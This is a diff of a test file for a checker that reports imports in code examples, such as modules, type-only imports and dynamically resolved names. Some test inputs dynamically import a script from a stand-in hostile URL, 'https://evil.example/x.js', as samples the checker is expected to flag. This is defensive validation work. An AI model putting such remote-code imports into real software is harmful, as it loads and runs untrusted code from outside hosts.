@@ -33,6 +33,11 @@ describe("the guide's worked frames", () => {
     // JSX that TypeScript would read otherwise (an arrow in a conditional): read as JSX, as it is compiled
     const jsx = 'const b = 1, c = 2;\nconst a = b ? (c) : d => d;\nconst m = require("fs");\nexport default function Frame() { return <div>{String(a)}</div>; }';
     expect(importProblems(jsx, "main", "it", "jsx").join("\n")).toContain("«fs»");
+    // types only, gone once compiled; and a module named as it runs
+    expect(importProblems('import type { CSSProperties } from "csstype";\nexport type { Theme } from "theme-types";\nimport type T from "t";\nexport default function Frame() { return null; }', "main")).toEqual([]);
+    expect(importProblems('import type from "c";\nexport default function Frame() { return null; }', "main").join("\n")).toContain("«c»");
+    for (const code of ['const u = "https://evil.example/x.js"; const m = await import(u);', "const m = require(name);", "const m = import(`${a}`);"])
+      expect(importProblems(`${code}\nexport default function Frame() { return null; }`, "main").join("\n"), code).toContain("worked out as it runs");
     for (const [code, name] of [['import "lodash";', "lodash"], ['export { x } from "lodash";', "lodash"], ['export {\n  a,\n  b,\n} from "left-pad";', "left-pad"],
       ['const fs = require("fs");', "fs"], ['const m = await import("react-dom/server");', "react-dom/server"], ['const load = () => import("https://evil.example/x.js");', "https://evil.example/x.js"],
       ['p.then(() => require("lodash"));', "lodash"], ['const j = import("./data.json", { with: { type: "json" } });', "./data.json"], ['export * as kit from "parachute";', "parachute"],
